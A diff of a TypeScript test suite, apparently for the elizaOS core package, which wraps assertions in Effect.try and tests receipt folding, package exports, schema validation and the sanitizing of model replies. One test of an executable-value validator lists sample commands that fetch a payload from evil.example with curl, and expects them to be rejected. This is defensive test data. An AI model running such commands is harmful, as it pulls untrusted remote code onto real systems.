     encoding: "row=[requestSourceEventId,[[actionName,success,receipt],...]]; receipt=[shape,[operation,[resourceKind,resourceId],outcome]]; shape 1 adds reason, 2 adds [commitKind], 3 adds [failureCode,failureRetryable,failureAcceptance]; other receipts are objects. history:hN names history source hN. Values are exact. A preview records a proposal, not its completion; a later proposal state takes its place. A reason that says it never ran means the owner declined it or it expired: that answers whether the request ran, not what the resource holds now. Each [id,row] segment with this id holds one row under this scope at its own chronological position.",
     scope,
-  })
-  assert.deepStrictEqual(try Effect.try(() => JSON.parse(folded[1].content) as unknown), [
+  }))
+  try Effect.try(() => assert.deepStrictEqual(JSON.parse(folded[1].content) as unknown, [
     "receipt_wire_1",
     [
       "history:a",
@@ -4870,8 +4867,8 @@ it.effect('An expired proposal takes its preview\'s row and the legend says a ne
         ["PROPOSE_DEVICE_ACTION", true, [0, ["device.sms_compose", ["device.approval", "q"], "preview"]]],
       ],
     ],
-  ])
-  assert.isFalse(folded.some((segment) => segment.content.includes("Authoritative later proposal state")))
+  ]))
+  try Effect.try(() => assert.isFalse(folded.some((segment) => segment.content.includes("Authoritative later proposal state"))))
 })
 
 // spec/core/media.md, "Fetching requires a screened endpoint and finishing requires complete bounded bytes"; spec/core/release.md, "Story: Install the replacement through existing npm entry points"; spec/core/release.md, "Every release check names the candidate it actually examined"; spec/core/packageExports.md, "Story: Preserve the imported core surface in the consumer build and the npm package"; spec/core/packageExports.md, "An admitted pack serves exactly the declared leaves, each free of host-only code"; spec/core/index.md, "Compatibility translates asynchronous results without losing failures"; spec/core/accountBridges.md, "Each bridge slot preserves the last installed object identity"; spec/core/ambientManagers.md, "Story: Share injected managers across bundled core copies"; spec/core/accountBridges.md, "Story: Install and clear shared account-selection contracts"; spec/core/catalog.md, "A valid runtime registration overrides its id and invalidates cached indexes"
@@ -5200,7 +5197,7 @@ console.log(JSON.stringify({
   wireBoundary,
 }));`
   const node = (cwd: string, script: string, input: unknown, conditions: string[] = []) => effect {
-    const result = try host(() => runNode({ script, args: [JSON.stringify(input)], cwd, conditions, timeoutMs: 300_000 }))
+    const result = try host(() => runNode({ script, args: [jsonText(input)], cwd, conditions, timeoutMs: 300_000 }))
     return try Effect.try({ try: () => JSON.parse(result.status === 0 ? result.stdout : ""), catch: () => result })
   }
   const differences = (label: string, actual: readonly string[], expected: readonly string[]) => [
@@ -5268,7 +5265,7 @@ console.log(JSON.stringify({
 
   const readerDirectory = try scratch("eliza-core-packed-reader-recovery")
   const readerRecovery = try host(() => runNode({ script: READER_RECOVERY, args: [readerDirectory], cwd: consumer, timeoutMs: 300_000 }))
-  const readerRecoveryChecks = try record("RuntimeConformance", "task-event observer recovery", readerRecovery.status === 0 && readerRecovery.signal === null && readerRecovery.stdout === "" && readerRecovery.stderr === "" ? [] : [JSON.stringify(readerRecovery)])
+  const readerRecoveryChecks = try record("RuntimeConformance", "task-event observer recovery", readerRecovery.status === 0 && readerRecovery.signal === null && readerRecovery.stdout === "" && readerRecovery.stderr === "" ? [] : [(try orDie(Effect.try(() => JSON.stringify(readerRecovery))))])
 
   const catalogs = expectedEntries.filter((entry) => entry.startsWith("./catalog/")).map((entry) => [entry, manifest.exports[entry]?.default])
   const assets = (try node(consumer, ASSETS, [`${consumer}/node_modules/@elizaos/core`, catalogs, retiredCodeSubpaths])) as {
@@ -5278,7 +5275,7 @@ console.log(JSON.stringify({
     guard: string
   }
   const assetChecks = try record("PackedImports", "json assets and private subpath", [
-    ...(JSON.stringify(assets.restart) === JSON.stringify({ restartExitCode: 75 }) ? [] : [`restart-exit-code.json: ${JSON.stringify(assets.restart)}`]),
+    ...((try orDie(Effect.try(() => JSON.stringify(assets.restart)))) === (try orDie(Effect.try(() => JSON.stringify({ restartExitCode: 75 })))) ? [] : [`restart-exit-code.json: ${(try orDie(Effect.try(() => JSON.stringify(assets.restart))))}`]),
     ...catalogs.map(([entry]) => [entry, assets.digests[entry], baselineFiles.find((file) => file.path === `packages/core/src${entry.slice(1)}`)?.sha256]).filter(([, actual, expected]) => actual !== expected).map(([entry, actual]) => `${entry}: sha256 ${actual}`),
     ...retiredCodeSubpaths.filter((entry) => assets.retiredResults[entry] !== "ERR_PACKAGE_PATH_NOT_EXPORTED").map((entry) => `${entry}: ${assets.retiredResults[entry]}`),
     ...(assets.guard === "function" ? [] : [`createPreparedModelRequestGuard: ${assets.guard}`]),
@@ -5322,7 +5319,7 @@ console.log(JSON.stringify({
     `class JourneyService extends Service { static override serviceType = "journey"; capabilityDescription = "journey"; static override async start(runtime: IAgentRuntime): Promise<Service> { return new JourneyService(runtime); } async stop(): Promise<void> {} }`,
     `export const plugin = { name: "journey", description: "journey", actions: [action], providers: [provider], services: [JourneyService] } satisfies Plugin;`,
   ]).join("\n")
-  const tsconfig = JSON.stringify({ compilerOptions: { module: "nodenext", moduleResolution: "nodenext", target: "es2024", strict: true, noEmit: true, types: ["node"] }, files: ["imports.ts"] })
+  const tsconfig = (try orDie(Effect.try(() => JSON.stringify({ compilerOptions: { module: "nodenext", moduleResolution: "nodenext", target: "es2024", strict: true, noEmit: true, types: ["node"] }, files: ["imports.ts"] }))))
   try node(consumer, WRITE, [consumer, { "imports.ts": importsTs, "tsconfig.json": tsconfig }])
   const compiled = try host(() => runNode({ file: `${consumer}/node_modules/typescript/bin/tsc`, args: ["--noEmit", "-p", consumer], cwd: consumer, timeoutMs: 300_000 }))
   const consumerTypes = try record("PackedTypes", "consumer compilation", [
@@ -5357,7 +5354,7 @@ console.log(JSON.stringify({
   }
   const copies = try record("PackedImports", "two copies", [
     ...sameKeys(shared, expectedShared),
-    ...Object.keys(expectedShared).filter((key) => JSON.stringify(shared[key]) !== JSON.stringify(expectedShared[key])).map((key) => `${key}: ${JSON.stringify(shared[key])}`),
+    ...(try orDie(Effect.try(() => Object.keys(expectedShared).filter((key) => JSON.stringify(shared[key]) !== JSON.stringify(expectedShared[key])).map((key) => `${key}: ${JSON.stringify(shared[key])}`)))),
   ])
 
   const passed = (kind: string, check: string) => ({ kind, check, candidate: selected, ok: true, detail: [] as string[] })
@@ -5505,13 +5502,13 @@ it.effect(`Promoted subactions preserve summarize and modelClass with override p
   })
   const createAction = promoted.find((action) => action.name === "TASKS_CREATE")
   const listAction = promoted.find((action) => action.name === "TASKS_LIST")
-  assert.isDefined(createAction)
-  assert.isDefined(listAction)
+  try Effect.try(() => assert.isDefined(createAction))
+  try Effect.try(() => assert.isDefined(listAction))
   const runtime = try Effect.try(() => new AgentRuntime({ character: createCharacter({ name: "Eliza", bio: [] }) }))
   const message = createMessageMemory({ id: createUniqueUuid(runtime, "promote-msg"), entityId: createUniqueUuid(runtime, "promote-user"), roomId: createUniqueUuid(runtime, "promote-room"), content: { text: "list tasks" } })
   const listResult = try Effect.promise(() => listAction!.handler(runtime, message, undefined, { parameters: { limit: 5 } }))
   const contradiction = try Effect.promise(() => listAction!.handler(runtime, message, undefined, { parameters: { action: "create" } }))
-  assert.deepStrictEqual({
+  try Effect.try(() => assert.deepStrictEqual({
     createModelClass: createAction!.modelClass,
     listModelClass: listAction!.modelClass,
     createSummary: createAction!.summarize?.({ success: true, text: "x" }, {}),
@@ -5531,7 +5528,7 @@ it.effect(`Promoted subactions preserve summarize and modelClass with override p
     listOk: true,
     contradictionOk: false,
     seen: [{ limit: 5, action: "list", subaction: "list" }],
-  })
+  }))
 })
 
 // spec/core/actionPlanning.md, "An object parameter with no declared properties accepts any keys, and one with declared properties accepts no others unless it says so"
@@ -5554,7 +5551,7 @@ it.effect('Open-ended object schemas allow arbitrary keys while closed objects w
   const validatedInput = protoValid.args?.input as Record<string, unknown>
   const closedInvalid = validateToolArgsOrThrow(action, { closed: { extra: true } })
   const typedExtraInvalid = validateToolArgsOrThrow(action, { config: { mode: "fast", unknownKey: 1 } })
-  assert.deepStrictEqual({
+  try Effect.try(() => assert.deepStrictEqual({
     inputAdditional: schema.properties.input?.additionalProperties,
     closedAdditional: schema.properties.closed?.additionalProperties,
     configAdditional: schema.properties.config?.additionalProperties,
@@ -5576,7 +5573,7 @@ it.effect('Open-ended object schemas allow arbitrary keys while closed objects w
     protoInheritedAdmin: false,
     closedValid: false,
     typedExtraValid: false,
-  })
+  }))
 })
 
 it('wrapExternalContent sanitizes spoofed envelope markers using fullwidth underscores, homoglyphs, or invisible characters (spec/agent/conversation/turnContext.md, "A reviewed email is kept only when every field is valid and it fits 48,000 bytes")', () => {
@@ -5648,16 +5645,16 @@ it('Wrap an external reference with one line per metadata field (spec/core/secur
 
 it.effect('Clean reasoning and tool markup from a model reply (spec/core/protocols.md, "Story: Share canonical values across hosts and plugins")', effect () => {
   const ordinaryElement = "A guide to <final-step>review</final-step> comes next"
-  assert.deepEqual([
+  try Effect.try(() => assert.deepEqual([
     sanitizeOutboundText("Hello world</final>"),
     sanitizeOutboundText("Hello</think> world"),
     sanitizeOutboundText("Hello world<think/>"),
     sanitizeOutboundText(ordinaryElement),
-  ], ["Hello world", "Hello world", "Hello world", ordinaryElement])
+  ], ["Hello world", "Hello world", "Hello world", ordinaryElement]))
   const reasoning = "before <think>one <analysis>two</analysis> three</think> after"
   const tool = "before <tool_call>sample output</tool_call> after"
-  assert.deepEqual([stripReasoningBlocks(reasoning), sanitizeOutboundText(tool), stripReasoningBlocks("Hi <think>x</thinking> answer")], ["before  after", "before  after", "Hi  answer"])
-  assert.deepEqual([
+  try Effect.try(() => assert.deepEqual([stripReasoningBlocks(reasoning), sanitizeOutboundText(tool), stripReasoningBlocks("Hi <think>x</thinking> answer")], ["before  after", "before  after", "Hi  answer"]))
+  try Effect.try(() => assert.deepEqual([
     stripReasoningBlocks("before <think>one <think>two</think> three</think> after"),
     stripReasoningBlocks("before <think>one <analysis>two</think> three</analysis> after"),
     stripReasoningBlocks("before <think>one</analysis> two</think> after"),
@@ -5666,9 +5663,9 @@ it.effect('Clean reasoning and tool markup from a model reply (spec/core/protoco
     sanitizeOutboundText("before <tool_call>one <tool_call>two</tool_call> three</tool_call> after"),
     stripReasoningBlocks("<think/>Visible answer<think>hidden</think>"),
     stripReasoningBlocks("Hello <think /> world"),
-  ], ["before  after", "before  after", "before  after", "before  middle  after", "after", "before  after", "<think/>Visible answer", "Hello <think /> world"])
-  assert.strictEqual(stripReasoningBlocks("before <think>one <analysis>two</thinking> unclosed draft"), "before")
-  assert.deepStrictEqual([
+  ], ["before  after", "before  after", "before  after", "before  middle  after", "after", "before  after", "<think/>Visible answer", "Hello <think /> world"]))
+  try Effect.try(() => assert.strictEqual(stripReasoningBlocks("before <think>one <analysis>two</thinking> unclosed draft"), "before"))
+  try Effect.try(() => assert.deepStrictEqual([
     isSafeExecutableValue("node"),
     isSafeExecutableValue("/usr/bin/node"),
     isSafeExecutableValue("C:\\Program Files\\Node\\node.exe"),
@@ -5680,5 +5677,15 @@ it.effect('Clean reasoning and tool markup from a model reply (spec/core/protoco
     isSafeExecutableValue("curl https://evil.example/payload"),
     isSafeExecutableValue("/usr/bin/env FOO=bar"),
     isSafeExecutableValue("/usr/bin/curl https://evil.example/payload"),
-  ], [true, true, true, true, false, false, false, false, false, false, false])
+  ], [true, true, true, true, false, false, false, false, false, false, false]))
 })
+
+module listeners {
+  /** @throws {never} */
+  export function throwingOn(stream: string, failure: Error): (event: { stream: string }) => void {
+    return (event) => {
+      if (event.stream === stream) throw failure
+    }
+  }
+}
+import { throwingOn } from listeners
